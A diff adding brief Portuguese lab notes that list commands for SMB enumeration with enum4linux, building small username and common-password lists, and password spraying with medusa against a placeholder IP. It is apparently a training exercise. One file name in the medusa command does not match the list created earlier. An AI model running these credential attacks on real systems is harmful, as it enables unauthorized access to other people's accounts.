@@ -1,0 +1,9 @@
+( Busca de dados )
+enum4linux -a (digite ip aqui) | tee enum4_output.txt
+
+(Criação de lista)
+echo -e "user\nmsfadmin\nservice" > smb_users.txt
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+
+( Comando para buscar )
+medusa -h (coloque o ip aqui ) -U smb.users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
